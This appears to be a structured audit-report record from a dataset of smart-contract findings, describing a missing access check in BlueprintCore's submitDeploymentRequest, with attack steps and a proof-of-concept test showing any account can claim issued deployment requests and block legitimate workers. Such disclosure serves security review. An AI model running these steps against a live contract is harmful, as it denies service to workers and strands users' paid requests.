@@ -1,0 +1,33 @@
+{
+ "report_id": "446",
+ "claimed_severity": "High",
+ "title": "`submitDeploymentRequest` lacks access control allowing unauthorized acceptance of deployment requests",
+ "target_contracts": [
+  "BlueprintCore"
+ ],
+ "target_functions": [
+  "submitDeploymentRequest"
+ ],
+ "preconditions": [
+  "A deployment request exists with requestDeploymentStatus set to RequestDeploymentStatus.Issued"
+ ],
+ "attacker_capabilities": [
+  "any arbitrary account/EOA with no worker registration or private worker"
+ ],
+ "attack_steps": [
+  "Call submitDeploymentRequest(requestID) on an issued deployment request before any legitimate worker does",
+  "Function sets requestDeploymentStatus[requestID] to Pickup and requestDeploymentPickupAddress[requestID] to the attacker's address",
+  "Legitimate workers' subsequent calls to submitDeploymentRequest for the same request revert because the request is already picked up"
+ ],
+ "claimed_impact": "Any attacker can intercept and mark issued deployment requests as picked up, causing denial of service for legitimate workers and leaving users' paid deployment requests stuck with an unauthorized actor who will never fulfill them.",
+ "impact_type": "dos",
+ "has_coded_poc": true,
+ "coded_poc": "function test_submitDeploymentRequest_NoAccess() public {\n        string memory base64Proposal = \"test base64 proposal\";\n        string memory serverURL = \"app.crestal.network\";\n\n        // Add the payment address\n        blueprint.addPaymentAddress(address(mockToken));\n\n        // set zero cost for create agents, use any number less than 0\n        blueprint.setCreateAgentTokenCost(address(mockToken), 0);\n\n        // set zero cost for create agents, use any number less than 0\n        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 0);\n\n        // Create agent with token with no private worker\n        bytes32 requestId = blueprint.createAgentWithToken(projectId, base64Proposal, address(0), serverURL, address(mockToken));\n\n        // Attack action\n        blueprint.submitDeploymentRequest(projectId, requestId);\n\n        vm.startPrank(workerAddress);\n        vm.expectRevert();\n        blueprint.submitDeploymentRequest(projectId, requestId);\n        vm.stopPrank();\n\n    }",
+ "report_functions": [
+  "addPaymentAddress",
+  "createAgentWithToken",
+  "setCreateAgentTokenCost",
+  "setUpdateCreateAgentTokenCost",
+  "submitDeploymentRequest"
+ ]
+}
